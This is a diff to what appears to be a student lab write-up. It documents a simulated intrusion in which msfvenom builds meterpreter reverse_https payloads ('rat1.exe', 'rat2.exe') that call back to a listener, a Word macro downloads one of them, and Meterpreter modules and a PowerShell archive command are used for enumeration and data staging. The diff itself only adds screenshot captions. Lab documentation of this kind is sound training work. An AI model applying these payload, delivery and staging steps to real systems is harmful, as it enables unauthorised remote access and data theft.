@@ -19,7 +19,7 @@ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12001 -
 
 <h3> RAT 2</h3>
 <img width="1294" height="667" alt="image" src="https://github.com/user-attachments/assets/67b6f297-505f-4577-8978-ec236ae7a705" />
-
+This screenshot shows the "rat2.exe" being created with the command as shown below:
 
 ```shell
 
@@ -30,6 +30,8 @@ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12002 -
 <h3> Setting up listener </h3>
 
 <img width="907" height="380" alt="image" src="https://github.com/user-attachments/assets/50ebd82c-993b-4e3e-9ceb-b4705b0a7b19" />
+This screenshot shows the metasploit listener being set up for when the Windows VM runs the Microsoft Word Macro and downloads the rat. 
+The commands used to configure the listener are listed below. 
 
 ```shell
 
@@ -50,12 +52,14 @@ run
 <h1> Phase 1: Documentation </h1>
 <h3> Exfiltrating RAT 1</h3>
 <img width="645" height="471" alt="image" src="https://github.com/user-attachments/assets/7858272e-9f5c-470e-9ff8-e3230f00d599" />
+This screenshot shows the "rat1.exe" file being served using the python3 command. The command used is listed below:
 
 ```shell
 python3 -m http.server 8000
 ```
 
 <img width="1283" height="882" alt="image" src="https://github.com/user-attachments/assets/3fff000b-6086-4848-9d0c-298930c19f32" />
+This screenshot shows the Microsoft Word macro being configured to use the "rat1.exe". The full contents of the macro is listed below:
 
 ```Macro
 
@@ -119,10 +123,13 @@ End Sub
 ```
 
 <img width="725" height="698" alt="image" src="https://github.com/user-attachments/assets/01d14df4-31b5-40e4-bda8-7e3ff63dc50f" />
+This screenshot shows the "Week6_WordDoc.docx" being ran using the start winword command which opens the "Week6_WordDoc.docx" file in Microsoft Word. Once open, the macro initiates, and the "rat1.exe" is downloaded and changed to "launcher.exe" which then connects the Windows VM to the Linux VM.
 
 <img width="920" height="572" alt="image" src="https://github.com/user-attachments/assets/59d036de-d6ee-490c-b395-89beb429d8c3" />
+This screenshot shows the Windows VM successfully downloading "rat1.exe" shown in the Linux VM.
 
 <img width="1603" height="447" alt="image" src="https://github.com/user-attachments/assets/5c6371dd-bbdd-4539-9367-686a38803922" />
+This screenshot shows the successful connection and session opening from the Windows VM on the Kali VM. 
 
 <h1> Phase 2: Host Enumeration and Data Staging </h1>
 <h3> Objective: Perform comprehensive reconnaissance on the Windows 10 host using a mix of Meterpreter modules and custom scripting.
@@ -130,6 +137,7 @@ End Sub
 
 <h1> Phase 2: Documentation </h1>
 <img width="1562" height="984" alt="image" src="https://github.com/user-attachments/assets/afdb08e0-703d-4519-9928-97df5c73abd0" />
+This image shows the "getuid" command being ran to show the successful server username of "Desktop-64LA2VE\champuser". 
 
 | Meterpreter Module         | Command                                        | Information Retrieved                                |
 | -------------------------- | ---------------------------------------------- | ---------------------------------------------------- |
@@ -145,6 +153,7 @@ End Sub
 ```shell
 run post/windows/gather/enum_shares
 ```
+No network shares were found from running this Metasploit module. 
 
 <h2> 2. Installed Patches </h2>
 <img width="1170" height="426" alt="image" src="https://github.com/user-attachments/assets/712172e9-5872-4fcd-a3e6-7f652e73b000" />
@@ -152,6 +161,8 @@ run post/windows/gather/enum_shares
 ```shell
 run post/windows/gather/enum_patches
 ```
+Running the "enum_patches" Metasploit module came back with successfully shown installation dates for the patches.
+
 
 <h2> 3. Windows Services </h2>
 <img width="1598" height="873" alt="image" src="https://github.com/user-attachments/assets/7735bd30-a8d4-4e41-858e-7a625d8dd3e3" />
@@ -159,6 +170,7 @@ run post/windows/gather/enum_patches
 ```shell
 run post/windows/gather/enum_services
 ```
+Running the "enum_services" command showed the Windows services and their configurations    
 
 <h2> 4. Logged-On Users </h2>
 <img width="1220" height="806" alt="image" src="https://github.com/user-attachments/assets/92ae15b8-259d-402e-bfae-4edacb54249a" />
@@ -166,6 +178,7 @@ run post/windows/gather/enum_services
 ```shell
 run post/windows/gather/enum_logged_on_users
 ```
+Running the "enum_logged_on_users" Metasploit command shows the logged Current and recently logged-on users.   
 
 <h2> 5. Installed Applications </h2>
 <img width="1284" height="944" alt="image" src="https://github.com/user-attachments/assets/388a24e8-e5b6-45c5-a208-d6f438e97f5c" />
@@ -173,12 +186,24 @@ run post/windows/gather/enum_logged_on_users
 ```shell
 run post/windows/gather/enum_applications
 ```
+Running the "enum_applications" Metasploit command shows installed applications and versions  
 
 <h3> Running Enumeration.ps1 </h3>
 <img width="1063" height="677" alt="image" src="https://github.com/user-attachments/assets/90cb0388-91b9-4d5c-a3a1-17c72cec62f1" />
+This screenshot shows the previously created enumeration.ps1 script being ran through the Kali VM on the Windows system as requested. 
+
 <img width="643" height="436" alt="image" src="https://github.com/user-attachments/assets/da071dad-a09b-4cab-b520-766999a8730e" />
-<h3> Compression and Exfiltration of "enumeration.ps1" Enumerated Information </h3>
+This screenshot shows the outputs of running enumeration.ps1 inside of the C:\temp directory. 
+
+<h2> Compression and Exfiltration of "enumeration.ps1" Enumerated Information </h2>
 <img width="1276" height="613" alt="image" src="https://github.com/user-attachments/assets/3bdc3bd0-7995-44a4-9919-277b7ead3159" />
+This screenshot shows the "Compress-Archive" command being used to compress the contents of the C:\temp directory into "firstcampaign.zip", the full command is shown below:
+
+```shell
+powershell -Command "Compress-Archive -Path C:\temp\*.txt -Destination Path C:\temp\firstcampaign.zip - Force"
+
+```
+
 <img width="1186" height="481" alt="image" src="https://github.com/user-attachments/assets/4ffb1bb2-0121-45b1-a373-b5efd5549fdc" />
 
 
